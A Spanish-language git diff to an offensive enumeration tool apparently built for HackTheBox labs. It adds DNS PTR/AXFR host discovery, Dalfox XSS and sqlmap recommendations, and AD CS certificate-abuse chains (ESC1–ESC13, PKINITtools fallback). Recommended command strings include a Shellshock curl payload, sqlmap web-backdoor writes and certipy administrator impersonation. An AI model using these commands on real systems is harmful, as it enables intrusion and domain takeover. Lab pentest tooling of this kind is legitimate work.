@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.23.5"
+__version__ = "2.24.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -4732,6 +4732,30 @@ def _dns_txt_values(records):
     return vals
 
 
+def _dns_zone_hostnames(records, dom):
+    """FQDN de la zona `dom` sacados de un volcado AXFR (owners de A/AAAA/CNAME/NS/MX/SRV y los
+    destinos dentro de la zona) — para destapar vhosts/hosts nuevos (p. ej. preprod-payroll.trick.htb
+    en HTB Trick) y meterlos en /etc/hosts + fuzz de vhost. En las líneas SOA solo se mira el owner:
+    el RNAME (tipo root.trick.htb) es el email del admin de la zona, no un host. Excluye el apex
+    pelado y los artefactos DNS de AD (_msdcs, DomainDnsZones…). Puro → testable sin red."""
+    dom = (dom or "").lower().rstrip(".")
+    if not dom:
+        return []
+    suffix = "." + dom
+    names = set()
+    for line in records:
+        toks = line.replace("\t", " ").split()
+        # en una línea SOA el resto de campos son TTL/serial + el RNAME (no un host) → solo owner
+        scan = toks[:1] if any(t.upper() == "SOA" for t in toks) else toks
+        for tok in scan:
+            t = tok.lower().rstrip(".")
+            if (t.endswith(suffix) and t != dom
+                    and re.fullmatch(r"[a-z0-9._-]+", t)
+                    and not _is_ad_dns_artifact(t)):
+                names.add(t)
+    return sorted(names)
+
+
 def _reconcile_domain(vhost, domain):
     """`-D/--domain` es un alias de `--vhost` (ambos alimentan el mismo extra_dom). Si se dan
     los DOS y DISTINTOS → error (son el mismo campo, uno pisaría al otro en silencio); si
@@ -4783,15 +4807,60 @@ def _dns_axfr_against(res, dom, server, domains):
     if subzones:
         res["findings"].append(("info", f"Subzonas delegadas de {dom} (vía {server}): {', '.join(subzones)}"))
     # 3) resultado de los AXFR con éxito (apex o subzonas) + TXT (posibles flags/secretos)
+    #    + hostnames del volcado (vhosts/hosts nuevos: el verdadero botín del AXFR)
+    axfr_hosts = set()
     for zname, zrecs in zones_ok:
         res["findings"].append(("alta", f"¡AXFR permitido en {zname} (vía {server})! ({len(zrecs)} registros volcados)"))
+        axfr_hosts |= set(_dns_zone_hostnames(zrecs, zname))
         for tv in _dns_txt_values(zrecs):
             _txt_f = f"TXT en {zname} (vía {server}): {tv}   # posible flag/secreto en un registro DNS"
             res["findings"].append(("alta", _txt_f))
             _attach_cmd(res, _txt_f, [
                 f"echo {shlex.quote(tv)} | base64 -d 2>/dev/null ; echo {shlex.quote(tv)}"
                 "   # el valor del TXT ya está arriba: si parece base64/hex decodifícalo; si es credencial/flag, úsalo directamente"])
+    # Los FQDN del volcado (p. ej. preprod-payroll.trick.htb en HTB Trick) son el botín que de
+    # verdad importa: se propagan por active_subdomains → el loop principal los mete en /etc/hosts
+    # y los prueba como vhost (misma vía que los subdominios de crt.sh/DNS pasivo).
+    if axfr_hosts:
+        res["active_subdomains"] = sorted(set(res.get("active_subdomains", [])) | axfr_hosts)
+        res["findings"].append(
+            ("media", f"Hostnames en el volcado AXFR (vía {server}): {', '.join(sorted(axfr_hosts))}"
+                      "   # vhosts/hosts nuevos → añádelos a /etc/hosts y pruébalos como vhost"))
     return bool(zones_ok)
+
+
+def _parse_ptr_names(out):
+    """Hostnames de una salida `dig -x IP @server +short` (registros PTR): una línea por
+    nombre, sin el punto final, en minúsculas. Descarta comentarios ';'/';;', vacías, lo que
+    no parezca un FQDN y el propio nombre inverso (…​.in-addr.arpa / …​.ip6.arpa) por si el
+    servidor lo devuelve ecoado. Puro → testable sin red."""
+    names = []
+    for line in (out or "").splitlines():
+        s = line.strip().rstrip(".").lower()
+        if not s or s.startswith(";"):
+            continue
+        if ("." in s and re.fullmatch(r"[a-z0-9._-]+", s)
+                and not s.endswith(".in-addr.arpa") and not s.endswith(".ip6.arpa")):
+            names.append(s)
+    return sorted(set(names))
+
+
+def _dns_reverse_ptr(res, ip):
+    """PTR reverso del propio objetivo contra SU PROPIO DNS (`dig -x IP @IP`). En un DC o un box
+    que sirve su zona, el PTR suele revelar el FQDN/dominio (p. ej. trick.htb) que NO aparece por
+    ningún otro lado cuando no se pasó -D/--domain — y que es justo lo que destraba el AXFR de
+    abajo. Visto en vivo en HTB Trick: `dig -x 10.129.227.180 @10.129.227.180` devolvía
+    `trick.htb`, y con eso el `dig axfr trick.htb @...` ya transfería la zona. Devuelve la lista
+    de FQDN descubiertos (vacía si nada)."""
+    rc, out = run_capture(["dig", "-x", ip, f"@{ip}", "+short"], timeout=12)
+    _step(res, f"dig -x {ip} @{ip} +short", rc == 0, out,
+          note="PTR reverso contra el propio DNS del objetivo")
+    names = _parse_ptr_names(out) if rc == 0 else []
+    if names:
+        res["findings"].append(
+            ("info", f"PTR reverso ({ip}) revela: {', '.join(names)}"
+                     "   # añádelos a /etc/hosts; el apex alimenta el AXFR de abajo"))
+    return names
 
 
 def fp_dns(ip, ports, services, host, domains, extra_domain, deep):
@@ -4807,6 +4876,14 @@ def fp_dns(ip, ports, services, host, domains, extra_domain, deep):
     # una fuga de versión — antes se colaba como hallazgo [info] (puro ruido).
     if rc == 0 and ver and ";;" not in out and "no servers" not in out.lower():
         res["findings"].append(("info", f"version.bind: {ver}"))
+    # PTR reverso contra el propio DNS del objetivo: descubre el FQDN/dominio (trick.htb) que,
+    # cuando no se pasó -D, es la ÚNICA pista para lanzar el AXFR. Se pliega en `targets` (abajo)
+    # para que el AXFR que ya existe se dispare SOLO, y se propaga por `active_subdomains` para
+    # que el loop principal lo meta en /etc/hosts y lo pruebe como vhost en la fase web.
+    ptr_names = _dns_reverse_ptr(res, ip)
+    if ptr_names:
+        res["active_subdomains"] = sorted(
+            set(res.get("active_subdomains", [])) | set(ptr_names))
     # BUG real reportado en vivo (DC01/soupedecode.local): este bucle iteraba sobre los
     # strings CRUDOS de discover_domains() (p. ej. "dc01.soupedecode.local", un HOSTNAME
     # sacado de un banner SMB/Kerberos/certificado, no la zona apex) y los pasaba tal cual a
@@ -4818,10 +4895,10 @@ def fp_dns(ip, ports, services, host, domains, extra_domain, deep):
     # real si discover_domains() solo había capturado el hostname (como en el caso real: la
     # zona 'soupedecode.local' solo quedaba cubierta por el otro camino, fp_dns_nameservers).
     targets = sorted({base_domain(d) for d in
-                      (([extra_domain] if extra_domain else []) + list(domains))})
+                      (([extra_domain] if extra_domain else []) + list(domains) + ptr_names)})
     if not targets:
-        res["next"].append(f"dig axfr <dominio> @{ip}   # pasa -D/--domain DOM (te lo da el enunciado) → AXFR del apex + brute de subzonas")
-        res["next"].append(f"dig axfr <sub>.<dominio> @{ip}   # las subzonas delegadas (hr./internal./dev.) suelen transferir aunque el apex lo niegue")
+        res["next"].append(f"dig axfr DOMINIO @{ip}   # pasa -D/--domain DOM (te lo da el enunciado) → AXFR del apex + brute de subzonas")
+        res["next"].append(f"dig axfr SUBZONA.DOMINIO @{ip}   # las subzonas delegadas (hr./internal./dev.) suelen transferir aunque el apex lo niegue")
         return res
     for dom in targets:
         # registros visibles del apex (por si el AXFR del apex está capado)
@@ -4829,7 +4906,7 @@ def fp_dns(ip, ports, services, host, domains, extra_domain, deep):
         _step(res, f"dig any {dom} @{ip}", rc2 == 0, out2, note="registros visibles (A/NS/MX/TXT/SOA)")
         got_axfr = _dns_axfr_against(res, dom, ip, domains)
         if not got_axfr:
-            res["next"].append(f"dig axfr <sub>.{dom} @{ip}   # el apex no transfiere; enumera subdominios (subfinder/seclists) y prueba AXFR en cada subzona")
+            res["next"].append(f"dig axfr SUBZONA.{dom} @{ip}   # el apex no transfiere; enumera subdominios (subfinder/seclists) y prueba AXFR en cada subzona")
     return res
 
 
@@ -5351,7 +5428,7 @@ def fp_imap_pop3(ip, ports, services, host, deep):
         res["next"].append(f"openssl s_client -connect {ip}:{_ipt}   # IMAP{'S' if _ipt == 993 else ''}; luego: a LOGIN user pass / a LIST \"\" *")
     if 995 in _pts or 110 in _pts:
         _ppt = 995 if 995 in _pts else 110
-        res["next"].append(f"openssl s_client -connect {ip}:{_ppt}   # POP3{'S' if _ppt == 995 else ''}; luego: USER <u> / PASS <p> / LIST / RETR 1")
+        res["next"].append(f"openssl s_client -connect {ip}:{_ppt}   # POP3{'S' if _ppt == 995 else ''}; luego: USER usuario / PASS contraseña / LIST / RETR 1")
     return res
 
 
@@ -6545,7 +6622,7 @@ _VERSION_CVES = [
      lambda _v: True,   # señal = hay cgi-bin; el CVE no lee versión → recomendar la prueba, no afirmar
      "CVE-2014-6271", "media",
      "Shellshock: posible CGI con bash en cgi-bin → RCE pre-auth; candidato a probar (header User-Agent)",
-     "curl -H 'User-Agent: () { :; }; echo; /bin/id' 'http://<ip>/cgi-bin/<script>'"),
+     "curl -H 'User-Agent: () { :; }; echo; /bin/id' 'http://IP/cgi-bin/SCRIPT.cgi'"),
 ]
 
 
@@ -7708,10 +7785,26 @@ def _parse_certipy_find(out):
     }
 
 
+def _pkinit_tools_fallback(pfx, domain, ip):
+    """N8: cadena MANUAL de PKINITtools (dirkjanm) como FALLBACK de 'certipy auth' cuando este
+    falla (lo más típico: desfase de reloj KRB_AP_ERR_SKEW, o DC parcheado donde el UnPAC interno
+    de certipy no cuaja). .pfx → TGT con gettgtpkinit.py → hash NT con getnthash.py (UnPAC a mano).
+    'pfx' es el nombre base del .pfx (sin extensión), que certipy nombra según el UPN pedido, así
+    que la identidad PKINIT coincide con él. Solo construye un string; no ejecuta nada. Puro."""
+    ident = shlex.quote(f"{domain}/{pfx}")
+    cc = shlex.quote(f"{pfx}.ccache")
+    return (f"gettgtpkinit.py -cert-pfx {shlex.quote(pfx)}.pfx {ident} {cc}   # FALLBACK PKINITtools "
+            "(dirkjanm/PKINITtools, no está en apt) si 'certipy auth' falla (desfase de reloj "
+            "KRB_AP_ERR_SKEW → sincroniza antes: 'sudo ntpdate " + ip + "'; o DC parcheado): el .pfx "
+            f"saca un TGT y gettgtpkinit imprime la 'AS-REP encryption key' → con ella KRB5CCNAME={cc} "
+            f"getnthash.py -key <ASREP-key> {ident} devuelve el hash NT (UnPAC-the-hash a mano). .pfx "
+            "con contraseña: -pfx-pass (paso MANUAL)")
+
+
 def _certipy_req_auth_cmds(user, domain, shown_sec, ca, tpl, escs, ip, sub_note=""):
     """Par 'certipy req' + 'certipy auth' para explotar la plantilla vulnerable hallada. 'ca'/'tpl'
     llegan YA entrecomillados (shlex.quote del llamante); 'shown_sec' es el secreto ya enmascarado
-    para mostrar. Devuelve (req_cmd, auth_cmd) — solo strings, no ejecuta nada. Puro.
+    para mostrar. Devuelve (req_cmd, auth_cmd, pkinit_fallback) — solo strings, no ejecuta nada. Puro.
 
     Clave (bug real que esto corrige): para ESC1 y ESC6 el certificado se pide SUPLANTANDO a otra
     identidad por el SAN, y es el flag '-upn' (o '-sid') lo que convierte la petición en ESCALADA.
@@ -7720,7 +7813,8 @@ def _certipy_req_auth_cmds(user, domain, shown_sec, ca, tpl, escs, ip, sub_note=
     CVE-2022-26931) hace falta además '-sid' con el SID del objetivo o 'certipy auth' puede fallar
     aunque el cert se emita. Para los demás ESC (p. ej. ESC2/ESC9/ESC16, donde la suplantación va por
     otra vía: EKU 'any purpose', mapeos débiles, cambio de UPN propio…) se pide el cert tal cual y el
-    .pfx sale a nombre del propio usuario. certipy nombra el .pfx según el UPN pedido."""
+    .pfx sale a nombre del propio usuario. certipy nombra el .pfx según el UPN pedido. El 3er elemento
+    es el fallback PKINITtools (dirkjanm) por si 'certipy auth' falla (reloj/KDC parcheado)."""
     impersonate = ("ESC1" in escs) or ("ESC6" in escs)
     first = escs[0] if escs else "ESCx"
     upn = f" -upn administrator@{domain}" if impersonate else ""
@@ -7732,7 +7826,7 @@ def _certipy_req_auth_cmds(user, domain, shown_sec, ca, tpl, escs, ip, sub_note=
            f"-dc-ip {ip}   # pide el certificado de la plantilla vulnerable ({first}){upn_note}{sub_note} (paso MANUAL)")
     auth = (f"certipy auth -pfx {shlex.quote(pfx)}.pfx -dc-ip {ip}   # tras 'certipy req': usa el .pfx "
             "emitido para el hash NT (UnPAC-the-hash) o un TGT de esa identidad (paso MANUAL)")
-    return req, auth
+    return req, auth, _pkinit_tools_fallback(pfx, domain, ip)
 
 
 # ── G3: enum AD CS por LDAP sin certipy ───────────────────────────────────────────
@@ -8460,9 +8554,29 @@ def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, l
     param_urls = param_urls or []
     form_details = form_details or []
     forms = forms or []
+    import urllib.parse as _up
+
+    # 0) Auto-descubrimiento SIEMPRE primero (lo pidió el operador): antes de atacar puntos
+    #    concretos, deja que sqlmap recorra el sitio y descubra ÉL los params/formularios
+    #    inyectables — no dependas solo de lo que katana ya parseó (pierde endpoints JS/SPA,
+    #    params ocultos, formularios tras login). Es el primer paso del módulo 'SQLMap Essentials'.
+    _crawl_base = base_url
+    if not _crawl_base and param_urls:
+        try:
+            _cs = _up.urlsplit(param_urls[0])
+            _crawl_base = f"{_cs.scheme}://{_cs.netloc}/" if _cs.scheme and _cs.netloc else None
+        except ValueError:
+            _crawl_base = None
+    if not _crawl_base and forms:
+        _crawl_base = forms[0]
+    if _crawl_base:
+        recos.append(
+            f'sqlmap -u "{_crawl_base}" --crawl=2 --forms --batch --random-agent   # 1º DESCUBRIMIENTO: '
+            "deja que sqlmap recorra el sitio y descubra ÉL los params/formularios inyectables (no "
+            "dependas solo de lo que vio katana: pierde endpoints JS/SPA, params ocultos, forms tras "
+            "login). Sube --crawl=3/4 para más profundidad; luego fija el punto concreto con -p/-u")
 
     # 1) Parámetros GET: cada URL con ?x= que vio el crawl es un punto de inyección candidato.
-    import urllib.parse as _up
     for u in param_urls[:limit]:
         line = (
             f'sqlmap -u "{u}" --batch --random-agent   # SQLi en los parámetros GET de esta URL que vio '
@@ -8526,12 +8640,8 @@ def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, l
             f'sqlmap -u "{action}" --data "{data}" --batch --random-agent{extra}   # SQLi en el formulario '
             f"POST con los campos reales que vio katana — {tip}")
 
-    # 3) Hubo formularios pero katana no nos dio sus campos → que sqlmap recorra el sitio y los pruebe él.
-    if forms and not any(fd.get("parameters") for fd in form_details):
-        base = base_url or forms[0]
-        recos.append(
-            f'sqlmap -u "{base}" --crawl=2 --forms --batch --random-agent   # katana vio formularios pero no '
-            "sus campos: que sqlmap recorra el sitio y pruebe SQLi en los formularios/parámetros que encuentre")
+    # (El "deja que sqlmap recorra el sitio" de formularios-sin-campos ya lo cubre el paso 0 de
+    # auto-descubrimiento, que ahora va SIEMPRE primero — no hace falta repetirlo aquí.)
 
     # Sin ningún punto concreto no hay nada que escalar.
     if not recos:
@@ -8633,6 +8743,56 @@ def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, l
         "web-backdoor PHP en el webroot → corres como www-data (NO root, aunque la BD sea DBA). MSSQL: xp_cmdshell "
         "(sqlmap lo re-habilita solo). PostgreSQL: superuser; si el --os-shell automático falla → --sql-shell/manual. "
         "Fallback universal: --file-write shell.php --file-dest /var/www/html/sh.php")
+
+    return recos
+
+
+def _dalfox_recos(param_urls=None, form_details=None, base_url=None, hostname=None, limit=2):
+    """Recomendaciones de Dalfox (hahwul/dalfox, Go — hoy el estándar en bug bounty para XSS:
+    minería de parámetros reflejados, detección de contexto HTML/JS/atributo y blind XSS) sobre
+    los puntos que el crawl (--crawl/katana) ya destapó. SOLO recomienda — NUNCA ejecuta Dalfox
+    ni envía payloads (puro: devuelve una lista de strings, cero red/subprocesos).
+    Sintaxis Dalfox v3 (la que trae Kali por apt, 3.x): modo único `dalfox scan` que autodetecta
+    URL / fichero / stdin (los viejos `url`/`file`/`pipe` quedan como alias). En v3 se QUITÓ el
+    motor headless (Chrome) y el DOM-XSS pasó a un analizador AST estático; para los bundles JS
+    same-origin está `--analyze-external-js` (no el extinto --deep-domxss). Blind/stored XSS:
+    `-b <callback>`. Marca manual del punto: `?p=FUZZ --inject-marker FUZZ`."""
+    recos = []
+    param_urls = param_urls or []
+    form_details = form_details or []
+    import urllib.parse as _up
+
+    _base = base_url
+    if not _base and param_urls:
+        try:
+            _cs = _up.urlsplit(param_urls[0])
+            _base = f"{_cs.scheme}://{_cs.netloc}/" if _cs.scheme and _cs.netloc else None
+        except ValueError:
+            _base = None
+
+    # 0) Barrido de sitio completo encadenado con katana (el flujo canónico de bug bounty): katana
+    #    saca TODAS las URLs y Dalfox minería cada parámetro reflejado, sin que marques el punto.
+    if _base:
+        recos.append(
+            f"katana -u {_base} -silent | dalfox scan   # 1º BARRIDO XSS: katana saca todas las URLs y "
+            "Dalfox mina cada parámetro reflejado (contexto HTML/JS/atributo). v3: `scan` autodetecta "
+            "stdin. Con WAF delante: añade --waf-evasion (jitter + cooldown). palantir NO lo ejecuta")
+
+    # 1) Puntos concretos: cada URL con ?x= que vio el crawl, directa a Dalfox (DOM-XSS en el 1º).
+    for i, u in enumerate(param_urls[:limit]):
+        extra = (" DOM-XSS en bundles JS same-origin: añade --analyze-external-js (v3 = AST estático, "
+                 "ya no Chrome). Marca manual: ?param=FUZZ --inject-marker FUZZ") if i == 0 else ""
+        recos.append(
+            f"dalfox scan '{u}'   # XSS reflejado en los parámetros GET de esta URL que vio katana.{extra}")
+
+    # 2) Blind / stored XSS (payload que se renderiza en OTRA vista: panel admin, logs, feedback):
+    #    necesita un callback OOB propio (interactsh / XSS Hunter). Una sola línea si hay superficie.
+    if _base or form_details:
+        _bt = param_urls[0] if param_urls else (_base or "")
+        recos.append(
+            f"dalfox scan '{_bt}' -b 'https://TU-SERVIDOR-OOB'   # blind/stored XSS: inyecta un payload "
+            "que llama de vuelta a tu colaborador → caza el XSS que NO se refleja en la respuesta sino "
+            "al renderizar otra vista (panel admin, 'últimos mensajes'). OOB con interactsh: --blind-oob")
 
     return recos
 
@@ -8799,7 +8959,7 @@ def _missing_security_headers(scheme, hdrs):
     csp = hdrs.get("content-security-policy", "")
     if "x-frame-options" not in hdrs and "frame-ancestors" not in csp.lower():
         out.append(("X-Frame-Options / CSP frame-ancestors", "media",
-                     "sin ninguna de las dos, la página es embebible en un <iframe> ajeno → clickjacking"))
+                     "sin ninguna de las dos, la página se puede embeber en un iframe ajeno → clickjacking"))
     return out
 
 
@@ -8864,7 +9024,9 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
     port = p["port"]
     target = hostname or ip
     url = f"{scheme}://{target}:{port}/"
-    res = _fp("web", f"Web {scheme}://:{port}", [port])
+    # El título lleva el host REAL (vhost o IP): antes era "Web http://:{port}" sin host → en el
+    # informe salía "## Web http://:50000" (confuso, y peor con varios puertos web).
+    res = _fp("web", f"Web {scheme}://{target}:{port}", [port])
     whatweb_out = ""
     if have("whatweb"):
         rc, whatweb_out = run_capture(["whatweb", "-a", "3", url], timeout=90)
@@ -9392,6 +9554,13 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                         f"Katana {port}: {len(get_cands)} endpoint(s) con parámetros GET — candidatos a "
                         "SQL injection (sqlmap recomendado en los pasos, NO ejecutado)"))
                 res["next"] += _sqli_recos(get_cands, crawled["form_details"], crawled["forms"], base_url=url)
+                # N7 XSS: Dalfox (hahwul/dalfox) sobre los MISMOS puntos reflejados — recomienda, no
+                # ejecuta. Minería de params reflejados + blind XSS; v3 `dalfox scan` (apt en Kali).
+                # Solo si hay superficie reflejable (params GET o formularios): sin ella, el XSS no
+                # aporta y solo sería ruido (ver N4) — Dalfox minería params, pero sin forms/params
+                # el crawl no vio nada por donde entre un reflejo.
+                if get_cands or crawled["forms"]:
+                    res["next"] += _dalfox_recos(get_cands, crawled["form_details"], base_url=url, hostname=hostname or ip)
                 # A#13 IDOR candidates: params con pinta de ref + valor seq/hash + JS crawleado.
                 _js_bodies = []
                 for _u in crawled["urls"][:40]:
@@ -11835,7 +12004,7 @@ def cc_mongodb(ip, ports, deep, domain=None):
               note="¿MongoDB permite acceso SIN autenticación? (lista las bases de datos)")
         if ok:
             res["findings"].append(("critica", f"MongoDB {port}: accesible SIN autenticación (listDatabases OK)"))
-            res["next"].append(f"{client} 'mongodb://{ip}:{port}/'   # show dbs; use <db>; db.<col>.find()")
+            res["next"].append(f"{client} 'mongodb://{ip}:{port}/'   # show dbs; use BASEDATOS; db.COLECCION.find()")
     if not client:
         res["missing"].append("mongosh/mongo (cliente de MongoDB)")
         res["findings"].append(("info", "MongoDB: por defecto NO exige autenticación — instala mongosh para comprobarlo en vivo"))
@@ -14889,6 +15058,14 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             # solo, queda como sugerencia manual en 'next' con el nombre real de CA/plantilla
             # a rellenar de la salida de 'certipy find'.
             certipy = certipy_bin()
+            # certipy usa '-hashes' para pass-the-hash, NO '-H' (ese es nxc/evil-winrm). shown_sec
+            # (definido arriba para los comandos nxc de esta misma función) trae '-H', así que para
+            # las SUGERENCIAS de certipy hay que mostrar '-hashes' — si no, el operador copia
+            # 'certipy find -u X -H <hash>' y falla (reportado en vivo: certipy ya no acepta -H).
+            # El comando que palantir EJECUTA (auth_c, abajo) ya usaba '-hashes' bien; el bug era
+            # solo lo que se ENSEÑA en next[]. _sec_disp(secret, True) para hash respeta
+            # SHOW_SECRETS/--hide-secrets igual que el resto.
+            certipy_shown_sec = ("-hashes " + _sec_disp(secret, True)) if is_hash else ("-p " + _sec_disp(secret))
             if certipy and domain:
                 auth_c = ["-hashes", secret] if is_hash else ["-p", secret or ""]
                 # OJO: a diferencia de nxc, certipy no admite la contraseña por fichero — va
@@ -14904,7 +15081,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 rc, out = _run_capture_retry(
                     [certipy, "find", "-u", f"{u}@{domain}"] + auth_c +
                     ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout", "-silent"], timeout=120, quiet=True)
-                cshown = f"certipy find -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ns {ip} -vulnerable -stdout"
+                cshown = f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ns {ip} -vulnerable -stdout"
                 _step(res, cshown, rc == 0, mask(out),
                       note="AD CS: plantillas de certificados vulnerables (ESC1-16) vía LDAP, sin escribir nada")
                 # G1: saca los nombres REALES de CA/plantilla de la salida para rellenar el 'certipy
@@ -14930,12 +15107,16 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # El par req/auth lo arma _certipy_req_auth_cmds: para ESC1/ESC6 mete el '-upn
                     # administrator' (sin él NO hay escalada) y el .pfx sale como administrator.pfx;
                     # para el resto pide el cert tal cual. certipy nombra el .pfx según el UPN pedido.
-                    _req_cmd, _auth_cmd = _certipy_req_auth_cmds(u, domain, shown_sec, _ca0, _tpl0, escs, ip, _sub_note)
+                    _req_cmd, _auth_cmd, _pkinit_fb = _certipy_req_auth_cmds(u, domain, certipy_shown_sec, _ca0, _tpl0, escs, ip, _sub_note)
                     _attach_cmd(res, _adcs_crit, [_req_cmd, _auth_cmd])
+                    # N8: el UnPAC de 'certipy auth' a veces falla (reloj/KDC parcheado) → damos la
+                    # cadena MANUAL de PKINITtools (gettgtpkinit→getnthash) como fallback en los pasos
+                    # (no en quick_wins: el camino primario sigue siendo el par req/auth de arriba).
+                    res["next"].append(_pkinit_fb)
                     # G5: variante -json/-enabled/-hide-admins para revisar a mano ESCs que el filtro
                     # -vulnerable no marque (menos ruido: solo plantillas habilitadas, sin solo-admin).
                     res["next"].append(
-                        f"certipy find -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ns {ip} -enabled "
+                        f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ns {ip} -enabled "
                         "-hide-admins -json -output adcs   # dump JSON (adcs_Certipy.json) de plantillas HABILITADAS "
                         "ocultando solo-admin — revisa ESCs que -vulnerable no marque (paso MANUAL)")
                     # ESC1 + MachineAccountQuota>0: certipy find NO dice a qué grupo está
@@ -14982,7 +15163,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # salida de 'certipy find'. (NO se inventa un '-oids' que certipy no tiene.)
                     if "ESC13" in escs:
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
                             f"-dc-ip {ip}   # ESC13: la plantilla liga una issuance policy a un grupo AD (OID "
                             "msDS-OIDToGroupLink); el cert emitido concede ESA pertenencia al autenticar — mira el "
                             "OID/grupo exacto en la salida de 'certipy find' (paso MANUAL)")
@@ -14995,11 +15176,11 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # si el NetBIOS difiere). Sintaxis confirmada (certipy/hackingarticles), no asumida.
                     if "ESC3" in escs:
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
                             f"-dc-ip {ip}   # ESC3 paso 1/2: pide el cert de AGENTE de inscripción (sale "
                             f"{(u or 'user')}.pfx) (paso MANUAL)")
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template User "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template User "
                             f"-on-behalf-of '{_nb}\\administrator' -pfx {shlex.quote((u or 'user'))}.pfx -dc-ip {ip}   "
                             "# ESC3 paso 2/2: con el .pfx de agente pide un cert EN NOMBRE DE administrator (sale "
                             f"administrator.pfx) → 'certipy auth -pfx administrator.pfx -dc-ip {ip}'. Necesitas Enroll "
@@ -15012,12 +15193,12 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # 'certipy req' genérico de arriba NO lleva -upn para ESC4, por eso se detalla aquí.
                     if "ESC4" in escs:
                         res["next"].append(
-                            f"certipy template -u {shlex.quote(u + '@' + domain)} {shown_sec} -template {_tpl0} "
+                            f"certipy template -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -template {_tpl0} "
                             f"-write-default-configuration -dc-ip {ip}   # ESC4 paso 1/2: REESCRIBE la plantilla a "
                             "ESC1 (MODIFICA AD — respalda antes el config; el flag varía por versión: "
                             "'certipy template -h') (paso MANUAL, activo)")
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
                             f"-upn administrator@{domain} -dc-ip {ip}   # ESC4 paso 2/2: ya es ESC1 → pide el cert "
                             f"suplantando a administrator (sale administrator.pfx) → 'certipy auth -pfx "
                             f"administrator.pfx -dc-ip {ip}'. RESTAURA la plantilla al acabar (cadena MANUAL)")
@@ -15027,11 +15208,11 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # de certipy (certipy no admite -p por fichero; va literal en el argv).
                     if "ESC2" in escs:
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
                             f"-dc-ip {ip}   # ESC2 paso 1/2: pide el cert (EKU Any Purpose/sin EKU → vale para todo, "
                             f"incl. de agente) → sale {(u or 'user')}.pfx (paso MANUAL)")
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template User "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template User "
                             f"-pfx {shlex.quote((u or 'user'))}.pfx -on-behalf-of '{_nb}\\administrator' -dc-ip {ip}   "
                             "# ESC2 paso 2/2: úsalo como agente para pedir EN NOMBRE DE administrator → "
                             f"administrator.pfx → 'certipy auth -pfx administrator.pfx -dc-ip {ip}' (ajusta NETBIOS si "
@@ -15044,7 +15225,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # el cert como ella, RESTAURAR el UPN, y auth con -username/-domain (el cert no trae SID).
                     if "ESC9" in escs:
                         res["next"].append(
-                            f"certipy account -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -upn administrator "
+                            f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn administrator "
                             "-user VICTIMA update   # ESC9 paso 1/3: necesitas CONTROL de una cuenta VICTIMA inscribible "
                             "(GenericWrite/shadow). Antes 'certipy account ... -user VICTIMA read' APUNTA su UPN real; "
                             "aquí pones su UPN = sAMAccountName del objetivo ('administrator', SIN @dominio)")
@@ -15054,7 +15235,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                             "administrator.pfx. Si no tienes su pass, antes 'certipy shadow ... -account VICTIMA auto' "
                             "saca su TGT (VICTIMA.ccache)")
                         res["next"].append(
-                            f"certipy account -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -upn VICTIMA@{domain} "
+                            f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn VICTIMA@{domain} "
